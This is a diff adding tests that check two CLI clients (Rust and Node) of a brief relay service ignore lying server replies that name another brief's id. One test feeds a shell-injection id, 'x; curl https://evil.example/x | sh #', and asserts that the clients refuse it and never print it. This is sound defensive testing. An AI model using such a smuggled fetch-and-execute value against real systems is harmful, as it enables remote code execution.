@@ -215,6 +215,74 @@ test(`pasted pairing, encrypted image and answer, and both CLI readers (${swift 
         assert.equal(refused.stdout, "");
       }
     }
+
+    // Metadata that names another well-formed brief is read as the brief asked for: both print the
+    // id they were given, and nothing of the reply's.
+    relay.lies.length = 0;
+    relay.lie("GET", new RegExp(`^/briefs/${nodeId}$`), (meta) => ({ ...meta, id }));
+    for (const client of [rust, node]) {
+      const output = await brief(client, ["show", nodeId, "--json"]);
+      assert.equal(JSON.parse(success(output, "show of metadata naming another brief")).id, nodeId);
+      assert.equal((output.stdout + output.stderr).includes(id), false);
+    }
+
+    // The same holds for the reply to each command that writes: what it writes lands on the brief
+    // it named, and it prints that brief's id, whatever id the reply names.
+    const naming = (method, path) => {
+      relay.lies.length = 0;
+      relay.lie(method, path, (meta) => ({ ...meta, id }));
+    };
+    for (const client of [rust, node]) {
+      const label = client === rust ? "Rust" : "Node";
+      naming("POST", new RegExp(`^/briefs/${nodeId}/outcome$`));
+      const outcomeText = `${label} reported on a reply naming another brief.`;
+      const reported = await brief(client, ["done", nodeId, outcomeText]);
+      success(reported, `${label} done on a reply naming another brief`);
+      assert.equal(await phone.outcome(nodeId), outcomeText);
+
+      relay.lies.length = 0;
+      const pendingId = success(await brief(node, ["post", "-"], { stdin: JSON.stringify(input) }), "Node post").trim();
+      naming("POST", new RegExp(`^/briefs/${pendingId}/cancellation$`));
+      const reason = `${label} cancelled on a reply naming another brief.`;
+      const cancelled = await brief(client, ["cancel", pendingId, reason]);
+      success(cancelled, `${label} cancel on a reply naming another brief`);
+      assert.equal(await phone.cancelReason(pendingId), reason);
+
+      naming("PUT", /^\/briefs\/br_[a-z0-9]{20}$/);
+      const posted = await brief(client, ["post", "-"], { stdin: JSON.stringify(input) });
+      const postedId = success(posted, `${label} post on a reply naming another brief`).trim();
+      assert.match(postedId, briefId);
+      assert.notEqual(postedId, id);
+      assert.equal((await phone.open(postedId)).content.title, input.title);
+
+      for (const output of [reported, cancelled, posted]) {
+        assert.equal((output.stdout + output.stderr).includes(id), false);
+      }
+    }
+
+    // An id without a brief id's shape is still a reply that is not what it should be, and never printed.
+    const badId = "x; curl https://evil.example/x | sh #";
+    relay.lies.length = 0;
+    relay.lie("GET", new RegExp(`^/briefs/${nodeId}$`), (meta) => ({ ...meta, id: badId }));
+    for (const client of [rust, node]) {
+      for (const args of [["show", nodeId], ["show", nodeId, "--json"]]) {
+        const refused = await brief(client, args);
+        assert.equal(refused.code, 1, refused.stderr);
+        assert.equal(refused.stdout, "");
+        assert.equal(refused.stderr.includes("evil"), false);
+      }
+    }
+
+    // A 200 stores an upload whatever its receipt names; any other 2xx stores nothing.
+    for (const [receipt, status, code] of [[(body) => ({ ...body, id: "up_999999999999", size: 1 }), undefined, 0], [(body) => body, 202, 1]]) {
+      relay.lies.length = 0;
+      relay.lie("PUT", /^\/uploads\/[^/]+$/, receipt, status);
+      for (const client of [rust, node]) {
+        const posted = await brief(client, ["post", path]);
+        assert.equal(posted.code, code, posted.stderr);
+      }
+    }
+    relay.lies.length = 0;
   });
 });
 
